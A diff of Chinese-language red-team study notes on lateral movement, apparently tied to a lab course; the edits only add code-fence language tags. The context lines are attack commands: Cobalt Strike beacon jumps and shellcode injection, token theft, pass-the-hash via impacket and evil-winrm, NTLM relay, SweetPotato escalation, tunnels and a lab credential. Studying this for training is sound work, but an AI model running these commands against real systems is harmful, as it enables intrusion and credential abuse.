@@ -38,7 +38,7 @@ beacon> jump winrm64 web.dev.cyberbotic.io smb
 
 **通过 WinRM 手动连接**:
 
-```
+```bash
 evil-winrm -i <target_ip> -u <user> -p <pass>
 evil-winrm -i <target_ip> -u <user> -H <hash>
 evil-winrm -i <target_ip> -c cert.pem -k key.pem -S  # 证书认证
@@ -48,7 +48,7 @@ evil-winrm -i <target_ip> -c cert.pem -k key.pem -S  # 证书认证
 
 ## PsExec
 
-```
+```text
 beacon> jump psexec64 fs.dev.cyberbotic.io smb
 ```
 
@@ -62,7 +62,7 @@ beacon> jump psexec64 fs.dev.cyberbotic.io smb
 
 **通过 Impacket PsExec**:
 
-```
+```bash
 # 密码
 impacket-psexec <user>:<pass>@<target_ip>
 
@@ -78,7 +78,7 @@ impacket-psexec -k -no-pass <domain>/<user>@<target>
 
 ## Windows Management Instrumentation (WMI)
 
-```
+```text
 beacon> remote-exec wmi web.dev.cyberbotic.io C:\Windows\beacon.exe
 ```
 
@@ -89,7 +89,7 @@ beacon> remote-exec wmi web.dev.cyberbotic.io C:\Windows\beacon.exe
 
 **通过 Impacket WMI**:
 
-```
+```bash
 impacket-wmiexec <user>:<pass>@<target_ip>
 impacket-wmiexec -hashes :<hash> <user>@<target_ip>
 ```
@@ -98,7 +98,7 @@ impacket-wmiexec -hashes :<hash> <user>@<target_ip>
 
 ## DCOM
 
-```
+```text
 # 使用 Invoke-DCOM (需要导入脚本)
 # MMC20.Application 示例
 $com = [activator]::CreateInstance([type]::GetTypeFromProgID("MMC20.Application","<target>"))
@@ -116,7 +116,7 @@ $com.Document.ActiveView.ExecuteShellCommand("cmd.exe",$null,"/c calc.exe","7")
 
 ### spawn 命令
 
-```
+```text
 # 从 DNS Beacon 生成 HTTP Beacon
 beacon> spawn x64 http
 ```
@@ -132,7 +132,7 @@ beacon> spawn x64 http
 
 ### shinject / shspawn
 
-```
+```text
 # shspawn 生成进程并注入
 beacon> shspawn x64 C:\Payloads\msf_http_x64.bin
 
@@ -150,7 +150,7 @@ beacon> shinject <PID> x64 C:\Payloads\msf_http_x64.bin
 
 ### 令牌窃取
 
-```
+```text
 beacon> steal_token <PID>
 beacon> rev2self              # 恢复原始令牌
 ```
@@ -160,7 +160,7 @@ beacon> rev2self              # 恢复原始令牌
 
 ### make_token
 
-```
+```text
 beacon> make_token DEV\nlamb F3rrari
 ```
 
@@ -174,7 +174,7 @@ beacon> make_token DEV\nlamb F3rrari
 
 ### SOCKS 代理
 
-```
+```text
 # 在 Beacon 上启动 SOCKS 代理
 beacon> socks 1080          # SOCKS4a
 beacon> socks 1080 socks5   # SOCKS5
@@ -187,7 +187,7 @@ beacon> socks 1080 socks5   # SOCKS5
 
 ### ProxyChains (Linux 工具)
 
-```
+```text
 # 配置 proxychains.conf
 socks4 127.0.0.1 1080
 # 或
@@ -210,7 +210,7 @@ proxychains impacket-wmiexec DEV/jking@10.10.122.30
 
 ### 反向端口转发
 
-```
+```text
 beacon> rportfwd 8080 10.10.5.50 80
 ```
 
@@ -221,7 +221,7 @@ beacon> rportfwd 8080 10.10.5.50 80
 
 ### Chisel 隧道
 
-```
+```text
 # 服务端 (攻击机)
 ./chisel server --port 9000 --reverse
 
@@ -231,7 +231,7 @@ beacon> rportfwd 8080 10.10.5.50 80
 
 ### Ligolo 隧道
 
-```
+```bash
 # 代理端 (攻击机)
 sudo ligolo-proxy -selfcert
 
@@ -251,7 +251,7 @@ listener_add --addr 0.0.0.0:1234 --to 127.0.0.1:4321 --tcp
 
 ### SSH 隧道
 
-```
+```bash
 # 远程端口转发
 ssh -N -R 127.0.0.1:2080:10.4.50.215:5432 clay64@<source_ip> -i id_rsa
 
@@ -266,7 +266,7 @@ netsh interface portproxy add v4tov4 listenport=2222 listenaddress=<target_ip> c
 
 ## Kerberos 代理 (Pivoting with Kerberos)
 
-```
+```bash
 # 使用 AES 密钥通过代理获取 TGT
 proxychains getTGT.py -dc-ip 10.10.122.10 -aesKey <key> dev.cyberbotic.io/jking
 
@@ -295,7 +295,7 @@ python3 ticketConverter.py bfarmer.kirbi bfarmer.ccache
 
 ### 实施流程
 
-```
+```text
 1. WinDivert 将 445 → 8445
 2. rportfwd 8445 将流量转发到 Team Server:445
 3. ntlmrelayx 在 Team Server 上监听并中继
@@ -315,7 +315,7 @@ python3 ticketConverter.py bfarmer.kirbi bfarmer.ccache
 
 ### WebDAV 中继
 
-```
+```bash
 # 检查 WebClient 服务
 beacon> inline-execute C:\Tools\WebClient\WebClientBOF\WebClient.o
 
@@ -332,7 +332,7 @@ sudo proxychains ntlmrelayx.py -t ldaps://dc-2.dev.cyberbotic.io --shadow-creden
 
 ### 枚举与连接
 
-```
+```powershell
 # 通过 SPN 枚举 SQL Server
 beacon> powershell Get-SQLInstanceDomain
 
@@ -398,7 +398,7 @@ SELECT * FROM OPENQUERY("sql-1.cyberbotic.io", 'select @@servername; exec xp_cmd
   - EfsRpc
 - 强制 SYSTEM 服务认证到恶意命名管道 → 模拟 SYSTEM
 
-```
+```text
 beacon> execute-assembly C:\Tools\SweetPotato\SweetPotato\bin\Release\SweetPotato.exe -p C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -a "-w hidden -enc <base64>"
 ```
 
@@ -408,7 +408,7 @@ beacon> execute-assembly C:\Tools\SweetPotato\SweetPotato\bin\Release\SweetPotat
 
 ### 凭据使用
 
-```
+```bash
 # 密码
 evil-winrm -i <target> -u <user> -p <pass>
 impacket-wmiexec <user>:<pass>@<target>
@@ -433,7 +433,7 @@ smbclient //<target>/<share> -U <user> --pw-nt-hash <hash>
 
 ### 批量横向
 
-```
+```bash
 # netexec
 netexec smb 10.10.12.13-14 -u <user> -p <pass> -x "whoami /priv"
 netexec winrm 10.10.12.13-14 -u <user> -p <pass>
